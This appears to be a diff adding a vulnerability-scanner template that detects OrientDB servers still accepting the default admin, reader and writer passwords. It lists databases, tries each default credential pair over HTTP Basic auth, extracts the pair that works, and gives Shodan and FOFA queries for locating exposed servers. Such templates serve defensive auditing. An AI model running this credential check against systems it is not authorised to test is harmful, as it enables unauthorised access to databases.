@@ -1,0 +1,72 @@
+id: orientdb-default-login
+
+info:
+  name: OrientDB - Default Login
+  author: pdneo
+  severity: high
+  description: |
+    An OrientDB database accepted one of the default database users admin / admin, reader / reader or writer / writer. OrientDB up to 3.1 creates these three users in every new database (security.createDefaultUsers=true), and databases carried over from those versions keep them. The admin user has full control of the database's records, schema, functions and users; reader and writer can read or modify its data.
+  reference:
+    - https://orientdb.dev/docs/3.1.x/security/OrientDB-Security-Guide.html
+    - https://orientdb.dev/docs/3.0.x/admin/Configuration.html
+    - https://orientdb.dev/docs/3.2.x/release/3.2/Upgrading-to-OrientDB-3.2.html
+    - https://orientdb.dev/docs/3.2.x/misc/OrientDB-REST.html
+  classification:
+    cpe: cpe:2.3:a:orientdb:orientdb:*:*:*:*:*:*:*:*
+  metadata:
+    max-request: 4
+    vendor: orientdb
+    product: orientdb
+    shodan-query: http.html:"OrientDB Server"
+    fofa-query: body="OrientDB Server"
+  tags: orientdb,default-login,database
+
+http:
+  - raw:
+      - |
+        GET /listDatabases HTTP/1.1
+        Host: {{Hostname}}
+        Accept: application/json
+
+    extractors:
+      - type: regex
+        name: database
+        part: body
+        internal: true
+        group: 1
+        regex:
+          - '"databases"\s*:\s*\[\s*"([A-Za-z0-9_.-]+)"'
+
+  - raw:
+      - |
+        GET /database/{{database}} HTTP/1.1
+        Host: {{Hostname}}
+        Authorization: Basic {{base64(username + ':' + password)}}
+        Accept: application/json
+
+    payloads:
+      username:
+        - admin
+        - reader
+        - writer
+      password:
+        - admin
+        - reader
+        - writer
+    attack: pitchfork
+    stop-at-first-match: true
+    disable-cookie: true
+
+    matchers:
+      - type: dsl
+        dsl:
+          - 'status_code == 200'
+          - 'contains(content_type, "application/json")'
+          - 'contains(body, "\"currentUser\":\"" + username + "\"")'
+          - 'contains(body, "\"classes\":[")'
+        condition: and
+
+    extractors:
+      - type: dsl
+        dsl:
+          - 'database + " " + username + ":" + password'
